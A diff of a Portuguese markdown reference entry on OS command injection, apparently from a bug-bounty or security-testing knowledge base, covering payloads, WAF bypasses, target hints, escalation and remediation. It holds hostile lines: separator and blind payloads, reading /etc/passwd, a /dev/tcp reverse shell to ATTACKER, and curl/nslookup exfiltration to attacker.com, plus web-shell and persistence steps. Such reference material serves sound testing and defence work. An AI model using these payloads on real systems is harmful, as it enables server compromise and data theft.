@@ -10,9 +10,11 @@ vrt_id: "injection.remote_code_execution.command_injection"
 ---
 
 ## Summary
+
 Entrada do usuário é passada para um shell do sistema operacional sem sanitização, permitindo executar comandos arbitrários, ler arquivos, pivotar na rede e comprometer o servidor.
 
 ## Description
+
 Command injection ocorre quando a aplicação monta comandos (`ping`, `nslookup`, `convert`, `ffmpeg`, `git`, `tar`, `curl`) concatenando entrada do usuário. Caracteres de controle (`;`, `|`, `&`, `` ` ``, `$()`, newline) permitem encadear comandos. Variantes:
 
 - **In-band:** saída do comando é refletida na resposta.
@@ -23,6 +25,7 @@ Command injection ocorre quando a aplicação monta comandos (`ping`, `nslookup`
 Linguagens com `Runtime.exec`, `ProcessBuilder`, `os.system`, `subprocess` com `shell=True`, `child_process.exec`, `backticks` e `system()` são vetores comuns.
 
 ## Impact
+
 - Execução remota de código no servidor (RCE).
 - Leitura/escrita de arquivos e exfiltração de dados.
 - Instalação de backdoors, mineração e persistência.
@@ -31,6 +34,7 @@ Linguagens com `Runtime.exec`, `ProcessBuilder`, `os.system`, `subprocess` com `
 - Impacto CRITICAL.
 
 ## Payloads and Bypasses
+
 ```bash
 # Separadores básicos
 ; id
@@ -71,6 +75,7 @@ $(sleep 5)
 ```
 
 WAF bypass:
+
 ```bash
 # Espaços alternativos
 cat$IFS/etc/passwd
@@ -100,6 +105,7 @@ a=i;b=d;$a$b
 ```
 
 Argument injection:
+
 ```bash
 # Ferramentas que aceitam flags perigosas
 --output=/var/www/html/shell.php
@@ -112,11 +118,13 @@ Argument injection:
 Casos reais e mentalidade de ataque (RWBH): Yahoo e Uber (ferramentas de diagnóstico/conversão) mostram injeção em ping/DNS e argument injection; o atacante usa `;`, `|`, `$IFS` e OOB quando a saída é cega.
 
 ## Target Context (Crawler Hints)
+
 - **Parâmetros comuns:** `cmd`, `exec`, `command`, `ping`, `query`, `host`, `ip`, `domain`, `url`, `filename`, `dir`, `path`, `process`, `system`, `run`, `target`, `address`, `port`.
 - **Paths comuns:** `/api/ping`, `/api/dns`, `/api/tools`, `/api/convert`, `/api/export`, `/api/backup`, `/admin/system`, `/diagnostics`, `/webhook`.
 - **Sinais:** funcionalidades de ping/DNS/WHOIS; conversão de mídia; backup; erros com saída de shell; atraso com `sleep`; resposta com `uid=`.
 
 ## Escalation Techniques
+
 - **RCE direto:** qualquer command injection e RCE -- `id`, `whoami`, reverse shell (`bash -i >& /dev/tcp/ATTACKER/4444 0>&1`).
 - **Exfiltracao OOB:** quando a saida nao e refletida, usar `curl http://attacker.com/$(whoami)` ou DNS (`nslookup $(cat /etc/passwd | base64).attacker.com`).
 - **Persistence:** escrever crontab, SSH authorized_keys ou web shell para manter acesso.
@@ -124,6 +132,7 @@ Casos reais e mentalidade de ataque (RWBH): Yahoo e Uber (ferramentas de diagnó
 - **Container escape:** se a app roda em container, verificar se ha montagens privilegiadas ou `--privileged` para escapar para o host.
 
 ## Hunting Methodology
+
 1. Identificar funcionalidades que interagem com o OS: ping, DNS lookup, conversao de arquivos, backup, diagnosticos, webhook.
 2. Injetar metacaracteres de shell: `;`, `|`, `||`, `&&`, `` ` ``, `$(...)`, `\n`, `%0a`.
 3. Para blind injection: usar `sleep 5` e medir tempo de resposta; ou usar OOB com dominio controlado.
@@ -132,6 +141,7 @@ Casos reais e mentalidade de ataque (RWBH): Yahoo e Uber (ferramentas de diagnó
 6. Verificar se a aplicacao usa shell wrapper (`/bin/sh -c`) ou execucao direta -- shell wrapper amplia vetores.
 
 ## False Positive Indicators
+
 - Aplicacao retorna erro ao receber metacaracteres mas nao executa o comando -- sanitizacao funciona.
 - Timeout no response nao e causado por `sleep` mas por carga/rede -- repetir e comparar com baseline.
 - OOB request recebido mas de IP diferente do servidor alvo -- pode ser scanner ou bot, nao a aplicacao.
@@ -152,22 +162,26 @@ Casos reais e mentalidade de ataque (RWBH): Yahoo e Uber (ferramentas de diagnó
 Fonte: cvelistV5 (MITRE CVE List v5 dataset)
 
 ## Recommendation
+
 1. Evitar shell: usar APIs nativas (`InetAddress`, bibliotecas de DNS, parsing de imagem) em vez de comandos.
 2. Se for inevitável, usar `ProcessBuilder` com lista de argumentos e **não** `shell=True`/`Runtime.exec(String)`; validar cada argumento.
+
 ```java
 ProcessBuilder pb = new ProcessBuilder("ping", "-c", "1", validatedHost);
 pb.redirectErrorStream(true);
 Process p = pb.start();
 ```
-3. Validar entrada com allowlist estrita (IP, hostname RFC, caminho conhecido); rejeitar metacaracteres e espaços.
-4. Nunca passar entrada para `sh -c`, `bash -c`, `cmd /c`, `eval`, backticks ou `system`.
-5. Aplicar least privilege ao processo, com usuário dedicado, filesystem read-only, seccomp/AppArmor e sem acesso à rede quando possível.
-6. Usar filas e workers isolados para operações perigosas; limitar tempo, memória e saída.
-7. Monitorar execuções, comandos anômalos e chamadas OOB; alertar.
-8. Exemplo Python:
+
+1. Validar entrada com allowlist estrita (IP, hostname RFC, caminho conhecido); rejeitar metacaracteres e espaços.
+2. Nunca passar entrada para `sh -c`, `bash -c`, `cmd /c`, `eval`, backticks ou `system`.
+3. Aplicar least privilege ao processo, com usuário dedicado, filesystem read-only, seccomp/AppArmor e sem acesso à rede quando possível.
+4. Usar filas e workers isolados para operações perigosas; limitar tempo, memória e saída.
+5. Monitorar execuções, comandos anômalos e chamadas OOB; alertar.
+6. Exemplo Python:
+
 ```python
 import subprocess, shlex
 subprocess.run(["ping", "-c", "1", validated_host], shell=False, timeout=5, check=True)
 ```
-9. Testar com payloads de separadores e OOB em ambiente autorizado.
 
+1. Testar com payloads de separadores e OOB em ambiente autorizado.
